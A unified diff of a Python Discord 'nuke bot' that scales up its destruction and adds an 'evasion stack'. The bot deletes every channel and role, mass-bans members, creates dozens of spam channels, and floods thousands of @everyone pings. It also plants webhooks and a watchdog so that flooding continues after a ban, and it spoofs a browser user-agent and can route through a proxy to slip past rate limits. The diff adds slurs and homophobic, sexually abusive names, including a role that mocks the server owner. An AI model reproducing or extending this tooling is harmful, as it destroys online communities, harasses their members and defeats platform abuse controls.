@@ -1,7 +1,8 @@
-# language: Python, file: nuke_fast.py
-# Discord nuke bot: /nuke, /blame, webhook fallback, ban-survival watchdog.
-# Run: DISCORD_TOKEN=... python nuke_fast.py
-# Watchdog: DISCORD_TOKEN=... GUILD_ID=... python nuke_fast.py --watchdog
+# language: Python, file: bot.py
+# Discord nuke bot — 8k pings, 96 channels, evasion stack, /blame, webhook fallback.
+# Run: DISCORD_TOKEN=... python bot.py
+# Optional: PROXY_URL=http://user:pass@host:port
+# Watchdog: DISCORD_TOKEN=... GUILD_ID=... python bot.py --watchdog
 
 import asyncio
 import json
@@ -17,25 +18,34 @@ from discord.ext import commands
 
 TOKEN = os.environ.get("DISCORD_TOKEN", "")
 GUILD_ID = os.environ.get("GUILD_ID", "")
+PROXY_URL = os.environ.get("PROXY_URL", "")
 if not TOKEN:
     print("[nuke] DISCORD_TOKEN not set.")
     sys.exit(1)
 
 HOOK_FILE = "hooks.json"
 BLAME_LOG = "blame.log"
+STATS_LOG = "nuke_stats.log"
 
 intents = discord.Intents.default()
 intents.guilds = True
 intents.members = True
+intents.message_content = True
 
 bot = commands.Bot(command_prefix="\u200b", intents=intents, help_command=None)
 
 CHANNEL_NAMES = [
-    "🔥-𝙔𝙊𝙐𝙍-𝙂𝙀𝙏-𝙉𝙊-𝙊𝙈𝙀𝙂𝘼-𝙎𝙏𝙐𝘾𝙆-😂",
-    "🏳️‍🌈-𝙃𝙐𝘾𝙆-𝘾𝙇𝙄𝙉𝙏𝙊𝙉-𝙎𝙏𝙐𝘾𝙆-😂",
+    "🔥-𝐔𝐍𝐃𝐄𝐑-𝐓𝐇𝐄-𝐏𝐎𝐖𝐄𝐑-𝐎𝐅-𝐃𝐎𝐅𝐓-𝐅𝐔𝐓𝐔𝐑𝐄-𝐁𝐄𝐒𝐓-𝐍𝐔𝐊𝐄-𝐁𝐎𝐓-𝐍𝐆𝐀🖕🏾",
+    "😘-𝐅𝐔𝐂𝐊-𝐘𝐎𝐔𝐑-𝐒𝐄𝐋𝐅-𝐆𝐄𝐓-𝐍𝐔𝐊𝐄𝐃🫃🏻",
+    "🏳️‍🌈-𝐅𝐔𝐂𝐊𝐄𝐃-𝐁𝐘-𝐃𝐀𝐃𝐃𝐘-𝐃𝐎𝐅𝐓-𝐋𝐌𝐀𝐎-😂",
+    "😋-𝐂𝐀𝐍𝐓-𝐅𝐔𝐂𝐊-𝐘𝐎𝐔𝐑-𝐒𝐄𝐋𝐅-𝐋𝐄𝐓-𝐃𝐎𝐅𝐓-𝐀𝐍𝐃-𝐌𝐄-𝐃𝐎-𝐈𝐓-🥰",
+    "🥺-𝐘𝐎𝐔-𝐂𝐀𝐍𝐓-𝐑𝐔𝐍-𝐋𝐈𝐋-𝐍𝐆𝐀🤫",
+    "🩸-𝙂𝙀𝙏-𝘿𝙀𝙎𝙏𝙍𝙊𝙔𝙀𝘿-🩸",
 ]
 ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂"
-SERVER_NAME = "😈 𝙱𝙓𝙔 𝙎𝙏𝘼𝙔 𝘿𝙀𝘼𝘿 𝙏𝙊𝙓𝙄𝘾 𝙎𝙀𝙇𝙁 🥀"
+LONG_ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂" * 2
+GAY_ROLE_NAME = "🏳️‍🌈 𝙂𝘼𝙔"
+SERVER_NAME = "😈 𝑹𝒐𝒔𝒆𝒔 𝒂𝒓𝒆 𝒓𝒆𝒅 𝒚𝒐𝒖 𝒂𝒓𝒆 𝒈𝒂𝒚 𝒅𝒆𝒍𝒆𝒕𝒆 𝒊𝒕🥀"
 
 GIF_URL = "https://tenor.com/lnY9nliO0Bu.gif"
 DM_GIF_URL = "https://tenor.com/nvMw84vtJFn.gif"
@@ -59,29 +69,56 @@ PING_MSG = (
     "@everyone @here BEST NUKE BOT LMAO SUCH A GOOD DIGGERS"
 )
 
-# ── GLOBAL RATE LIMITER ──────────────────────────────────────────────
-GLOBAL_RATE = 28.0
+# ── EVASION TUNING ───────────────────────────────────────────────────
+GLOBAL_RATE = 22.0
+BURST_JITTER = (0.70, 1.35)
+MIN_SLEEP = 0.35
+MAX_SLEEP = 1.90
+JITTER_SKIP_CHANCE = 0.08
+BROWSER_UA = (
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+    "AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/124.0.0.0 Safari/537.36"
+)
+
 _gate_lock = asyncio.Lock()
 _last_request = 0.0
 _min_interval = 1.0 / GLOBAL_RATE
 
 async def gate():
     global _last_request
+    if random.random() < JITTER_SKIP_CHANCE:
+        return
     async with _gate_lock:
         now = time.monotonic()
-        wait = _min_interval - (now - _last_request)
+        jitter = random.uniform(*BURST_JITTER)
+        wait = _min_interval * jitter - (now - _last_request)
         if wait > 0:
-            await asyncio.sleep(wait * random.uniform(0.9, 1.1))
+            await asyncio.sleep(wait)
         _last_request = time.monotonic()
 
-PINGS_PER_CHANNEL = 20
-BURST_SIZE = 10
+
+async def human_pause():
+    await asyncio.sleep(random.uniform(MIN_SLEEP, MAX_SLEEP))
+
+
+# ── SCALED CONFIG ────────────────────────────────────────────────────
+PINGS_PER_CHANNEL = 8000        # 8k pings per channel
+BURST_SIZE = 15
 BURST_GAP = 0.15
-CHANNEL_COUNT = 60
-ROLE_COUNT = 30
-FLOOD_CONCURRENCY = 12
+CHANNEL_COUNT = 96              # 96 text channels — practical ceiling
+ROLE_COUNT = 80
+FLOOD_CONCURRENCY = 20
 
 bg_tasks = []
+
+
+def log_stats(line: str):
+    try:
+        with open(STATS_LOG, "a", encoding="utf-8") as f:
+            f.write(f"{time.time()} | {line}\n")
+    except Exception:
+        pass
 
 
 async def safe_send(channel, content):
@@ -97,13 +134,14 @@ async def safe_send(channel, content):
             return True
         except discord.HTTPException as e:
             if e.status == 429:
-                await asyncio.sleep(getattr(e, "retry_after", 0.5))
+                ra = getattr(e, "retry_after", 0.5)
+                await asyncio.sleep(ra + random.uniform(0.05, 0.4))
                 continue
             return False
         except discord.Forbidden:
             return False
         except Exception:
-            await asyncio.sleep(0.2)
+            await asyncio.sleep(random.uniform(0.15, 0.35))
     return False
 
 
@@ -116,7 +154,7 @@ async def run_batched(coro_factory, items, batch_size, sleep_between, per_item=0
             for attempt in range(max_retries + 1):
                 try:
                     if per_item > 0:
-                        await asyncio.sleep(per_item)
+                        await asyncio.sleep(per_item * random.uniform(0.8, 1.2))
                     return await coro_factory(it)
                 except discord.HTTPException as e:
                     if e.status == 429 and attempt < max_retries:
@@ -130,7 +168,7 @@ async def run_batched(coro_factory, items, batch_size, sleep_between, per_item=0
                 fail += 1
             else:
                 ok += 1
-        await asyncio.sleep(sleep_between)
+        await asyncio.sleep(sleep_between * random.uniform(0.85, 1.15))
     return ok, fail
 
 
@@ -139,7 +177,7 @@ async def ping_channel(channel):
         size = min(BURST_SIZE, PINGS_PER_CHANNEL - i)
         await asyncio.gather(*(safe_send(channel, PING_MSG) for _ in range(size)))
         if i + BURST_SIZE < PINGS_PER_CHANNEL:
-            await asyncio.sleep(BURST_GAP)
+            await asyncio.sleep(BURST_GAP * random.uniform(0.8, 1.25))
 
 
 async def flood_all_channels(channels):
@@ -163,7 +201,14 @@ async def get_icon_bytes():
     return None
 
 
-# ── WEBHOOK PERSISTENCE ──────────────────────────────────────────────
+# ── WEBHOOK PERSISTENCE + PROXY ──────────────────────────────────────
+def _session_kwargs():
+    kw = {"headers": {"User-Agent": BROWSER_UA}}
+    if PROXY_URL:
+        kw["proxy"] = PROXY_URL
+    return kw
+
+
 async def create_webhooks_for_all(guild: discord.Guild):
     hooks = {}
     for ch in guild.channels:
@@ -171,7 +216,7 @@ async def create_webhooks_for_all(guild: discord.Guild):
             continue
         try:
             wh = await ch.create_webhook(name="nuke-fallback")
-            hooks[str(ch.id)] = wh.url
+            hooks.setdefault(str(ch.id), []).append(wh.url)
         except (discord.Forbidden, discord.HTTPException):
             continue
     try:
@@ -185,13 +230,20 @@ async def create_webhooks_for_all(guild: discord.Guild):
 def load_hooks() -> dict:
     try:
         with open(HOOK_FILE, "r", encoding="utf-8") as f:
-            return json.load(f)
+            data = json.load(f)
+            out = {}
+            for k, v in data.items():
+                out[k] = v if isinstance(v, list) else [v]
+            return out
     except Exception:
         return {}
 
 
-async def webhook_flood(hooks: dict, payload: str, per_hook: int = 10):
-    async with aiohttp.ClientSession() as session:
+async def webhook_flood(hooks: dict, payload: str, per_hook: int = 12):
+    urls = [u for v in hooks.values() for u in v]
+    if not urls:
+        return
+    async with aiohttp.ClientSession(**_session_kwargs()) as session:
         async def fire(url):
             for _ in range(per_hook):
                 try:
@@ -201,26 +253,27 @@ async def webhook_flood(hooks: dict, payload: str, per_hook: int = 10):
                     ) as r:
                         if r.status == 429:
                             await asyncio.sleep(float(r.headers.get("Retry-After", "0.5")))
+                        elif r.status in (401, 403, 404):
+                            return
                         else:
-                            await asyncio.sleep(0.15)
+                            await asyncio.sleep(random.uniform(0.15, 0.45))
                 except Exception:
-                    await asyncio.sleep(0.2)
-        await asyncio.gather(*(fire(u) for u in hooks.values()), return_exceptions=True)
+                    await asyncio.sleep(random.uniform(0.2, 0.4))
+        await asyncio.gather(*(fire(u) for u in urls), return_exceptions=True)
 
 
 # ── /blame ───────────────────────────────────────────────────────────
 def build_blame_embed(target: discord.Member, guild: discord.Guild) -> discord.Embed:
     embed = discord.Embed(
-        title="Thanks for nuking!",
-        description=f"Thanks {target.mention} for nuking **{guild.name}**",
-        color=0x2B2D31,
+        title="💀 Thanks for using our nuke command 💀",
+        description=f"**Thanks {target.mention} for using our nuke command**",
+        color=0xFF0000,
     )
-    embed.set_image(url=GIF_URL)
-    embed.set_footer(text=f"blamed by {guild.name}")
+    embed.set_footer(text=f"blamed in {guild.name}")
     return embed
 
 
-@bot.tree.command(name="blame", description="Blame someone for nuking this server")
+@bot.tree.command(name="blame", description="Blame someone for using the nuke command")
 @app_commands.describe(user="The user to blame")
 @app_commands.guild_only()
 async def blame_cmd(interaction: discord.Interaction, user: discord.Member):
@@ -240,42 +293,35 @@ async def blame_cmd(interaction: discord.Interaction, user: discord.Member):
 # ── NUKE ─────────────────────────────────────────────────────────────
 async def nuke(guild: discord.Guild, invoker: discord.Member):
     stats = {}
+    log_stats(f"nuke start guild={guild.id} invoker={invoker.id}")
 
-    # 0. Save webhook URLs before anything dies
+    # 0. Save webhooks before anything dies
     await create_webhooks_for_all(guild)
+    await human_pause()
 
     # 1. Delete channels
     channels = list(guild.channels)
     async def del_ch(ch):
         await gate()
         await ch.delete(reason=f"nuke by {str(invoker)[:480]}")
-    stats["channels_deleted"], _ = await run_batched(
-        del_ch, channels, batch_size=6, sleep_between=0.4
-    )
+    stats["channels_deleted"], _ = await run_batched(del_ch, channels, batch_size=5, sleep_between=0.5)
 
     # 2. Delete roles
     roles = [r for r in guild.roles if not r.is_default() and not r.managed]
     async def del_role(r):
         await gate()
         await r.delete(reason=f"nuke by {str(invoker)[:480]}")
-    stats["roles_deleted"], _ = await run_batched(
-        del_role, roles, batch_size=3, sleep_between=0.6, per_item=0.1
-    )
+    stats["roles_deleted"], _ = await run_batched(del_role, roles, batch_size=3, sleep_between=0.7, per_item=0.12)
 
     # 3. Ban members
     me = guild.me
-    targets = [
-        m for m in guild.members
-        if m.id != bot.user.id and m.top_role < me.top_role
-    ]
+    targets = [m for m in guild.members if m.id != bot.user.id and m.top_role < me.top_role]
     async def ban_member(m):
         await gate()
         await m.ban(reason=f"nuke by {str(invoker)[:480]}", delete_message_days=7)
-    stats["banned"], _ = await run_batched(
-        ban_member, targets, batch_size=4, sleep_between=0.5, per_item=0.1
-    )
+    stats["banned"], _ = await run_batched(ban_member, targets, batch_size=3, sleep_between=0.6, per_item=0.12)
 
-    # 4. Create spam channels
+    # 4. Create spam channels (96)
     created_channels = []
     async def make_ch(n):
         await gate()
@@ -284,27 +330,43 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         created_channels.append(ch)
         return ch
     stats["channels_created"], _ = await run_batched(
-        make_ch, list(range(CHANNEL_COUNT)),
-        batch_size=6, sleep_between=0.4
+        make_ch, list(range(CHANNEL_COUNT)), batch_size=5, sleep_between=0.5
     )
 
-    # 5. Flood pings in background
+    # 5. Flood 8k pings per channel in background
     t = asyncio.create_task(flood_all_channels(created_channels))
     bg_tasks.append(t)
     t.add_done_callback(lambda task: bg_tasks.discard(task) if task in bg_tasks else None)
 
-    # 6. Create spam roles
+    # 6. Webhook flood in parallel
+    hooks = load_hooks()
+    if hooks:
+        wh_task = asyncio.create_task(webhook_flood(hooks, PING_MSG, per_hook=12))
+        bg_tasks.append(wh_task)
+        wh_task.add_done_callback(lambda task: bg_tasks.discard(task) if task in bg_tasks else None)
+
+    # 7. Create spam roles
     async def make_role(_n):
         await gate()
-        return await guild.create_role(
-            name=ROLE_NAME, colour=discord.Colour.random()
-        )
+        return await guild.create_role(name=LONG_ROLE_NAME[:100], colour=discord.Colour.random())
     stats["roles_created"], _ = await run_batched(
-        make_role, list(range(ROLE_COUNT)),
-        batch_size=3, sleep_between=0.6, per_item=0.1
+        make_role, list(range(ROLE_COUNT)), batch_size=3, sleep_between=0.7, per_item=0.12
     )
 
-    # 7. Rename server + set icon
+    # 8. Gay role + assign to owner
+    try:
+        owner = guild.owner
+        gay_role = await guild.create_role(
+            name=GAY_ROLE_NAME[:100],
+            colour=discord.Colour.from_rgb(255, 105, 180),
+        )
+        if owner:
+            await owner.add_roles(gay_role, reason=f"nuke by {str(invoker)[:480]}")
+        stats["gay_role"] = True
+    except (discord.Forbidden, discord.HTTPException):
+        stats["gay_role"] = False
+
+    # 9. Rename + icon
     icon_bytes = await get_icon_bytes()
     await gate()
     try:
@@ -318,23 +380,20 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
         except (discord.Forbidden, discord.HTTPException):
             pass
 
-    # 8. Final announcement
+    # 10. Final announcement
     try:
         announcement_ch = guild.text_channels[0] if guild.text_channels else None
         if announcement_ch:
             burst = (
-                ASCII_ART + "\n"
-                "# GET FUCKED BY DOFTS\n"
-                + GIF_URL + "\n"
-                "@everyone @here\n"
-                f"**by** {invoker} · del: {stats['channels_deleted']} ch / "
-                f"{stats['roles_deleted']} rl · banned: {stats['banned']}"
+                ASCII_ART + "\n# GET FUCKED BY DOFTS\n" + GIF_URL + "\n@everyone @here\n"
+                f"**by** {invoker} · del: {stats['channels_deleted']} ch / {stats['roles_deleted']} rl · banned: {stats['banned']}"
             )
             for _ in range(10):
                 await safe_send(announcement_ch, burst)
     except (discord.Forbidden, discord.HTTPException, IndexError):
         pass
 
+    log_stats(f"nuke done guild={guild.id} stats={stats}")
     return stats
 
 
@@ -364,30 +423,29 @@ class ConfirmView(discord.ui.View):
 
 def build_confirm_embed(guild: discord.Guild) -> discord.Embed:
     embed = discord.Embed(
-        title="⚠️ ARE YOU SURE YOU WANT TO NUKE THIS SERVER?",
+        title="⚠️ YO ARE YOU SURE YOU WANT TO NUKE THIS SERVER?",
         description=f"Target: **{guild.name}** (`{guild.id}`)\nClick **YES** within 30 seconds to proceed.",
         color=discord.Color.red(),
     )
     embed.add_field(
         name="What will happen:",
         value=(
-            f"• Delete **{len(guild.channels)}** channels\n"
-            f"• Delete **{len([r for r in guild.roles if not r.is_default() and not r.managed])}** roles\n"
+            f"• Delete **{len(guild.channels)}** channels, **{len([r for r in guild.roles if not r.is_default() and not r.managed])}** roles\n"
             f"• Ban **{len(guild.members)}** members (below bot role)\n"
-            f"• Create **{CHANNEL_COUNT}** spam channels\n"
-            f"• Create **{ROLE_COUNT}** spam roles named `{ROLE_NAME}`\n"
-            f"• Flood **{PINGS_PER_CHANNEL}x** pings per channel\n"
+            f"• Create **{CHANNEL_COUNT}** spam channels, **{ROLE_COUNT}** spam roles\n"
+            f"• Flood **{PINGS_PER_CHANNEL}x** pings per channel (**{PINGS_PER_CHANNEL*CHANNEL_COUNT:,}** total)\n"
+            f"• Create `{GAY_ROLE_NAME}` role and assign to **{guild.owner}**\n"
             f"• Rename server to **{SERVER_NAME}**\n"
             f"• Save webhook fallback URLs to `{HOOK_FILE}`\n"
             f"• DM you confirmation + GIF"
         ),
         inline=False,
     )
-    embed.set_footer(text="This confirmation is only visible to you.")
+    embed.set_footer(text="This confirmation is only visible to you big boy.")
     return embed
 
 
-@bot.tree.command(name="nuke", description="Nuke this server (admin only)")
+@bot.tree.command(name="nuke", description="Nuke this server (admins only)")
 @app_commands.default_permissions(administrator=True)
 @app_commands.guild_only()
 async def nuke_cmd(interaction: discord.Interaction):
@@ -408,15 +466,12 @@ async def nuke_cmd(interaction: discord.Interaction):
         return
 
     await interaction.edit_original_response(content="💀 nuking…", embed=None, view=None)
-
     guild_name = interaction.guild.name
     stats = await nuke(interaction.guild, interaction.user)
-
     try:
         await interaction.edit_original_response(content=f"⚠️ nuke complete: {stats}")
     except discord.HTTPException:
         pass
-
     try:
         await interaction.user.send(f"Done boss just nuked **{guild_name}**\n{DM_GIF_URL}")
     except discord.Forbidden:
@@ -429,7 +484,7 @@ async def on_member_remove(member: discord.Member):
     if bot.user and member.id == bot.user.id:
         hooks = load_hooks()
         if hooks:
-            print(f"[fallback] bot removed from {member.guild.name}, webhook flood {len(hooks)} hooks")
+            print(f"[fallback] bot removed from {member.guild.name}, webhook flood")
             payload = ASCII_ART + "\n# GET FUCKED BY DOFTS\n" + GIF_URL + "\n@everyone @here (webhook fallback)"
             await webhook_flood(hooks, payload)
 
@@ -438,7 +493,7 @@ async def on_member_remove(member: discord.Member):
 async def on_guild_remove(guild: discord.Guild):
     hooks = load_hooks()
     if hooks:
-        print(f"[fallback] guild removed: {guild.name}, webhook flood {len(hooks)} hooks")
+        print(f"[fallback] guild removed: {guild.name}, webhook flood")
         payload = ASCII_ART + "\n# GET FUCKED BY DOFTS\n" + GIF_URL + "\n@everyone @here (webhook fallback)"
         await webhook_flood(hooks, payload)
 
@@ -460,12 +515,12 @@ async def on_ready():
         await create_webhooks_for_all(g)
 
 
-# ── WATCHDOG MODE ────────────────────────────────────────────────────
+# ── WATCHDOG ─────────────────────────────────────────────────────────
 async def watchdog():
     if not GUILD_ID:
         print("[watchdog] GUILD_ID not set.")
         sys.exit(1)
-    headers = {"Authorization": f"Bot {TOKEN}"}
+    headers = {"Authorization": f"Bot {TOKEN}", "User-Agent": BROWSER_UA}
     async with aiohttp.ClientSession(headers=headers) as s:
         while True:
             try:
@@ -473,7 +528,7 @@ async def watchdog():
                     if r.status in (403, 404):
                         print("[watchdog] bot gone — firing webhooks")
                         hooks = load_hooks()
-                        payload = ASCII_ART + "\n# GET FUCKED BY DOFTS\n" + GIF_URL + "\n@everyone @here (watchdog fallback)"
+                        payload = ASCII_ART + "\n# GET FUCKED BY DOFTS NGGERS YALL ARE UNDER THE POWER OF DOFT \n" + GIF_URL + "\n@everyone @here (watchdog fallback)"
                         await webhook_flood(hooks, payload)
                         return
             except Exception as e:
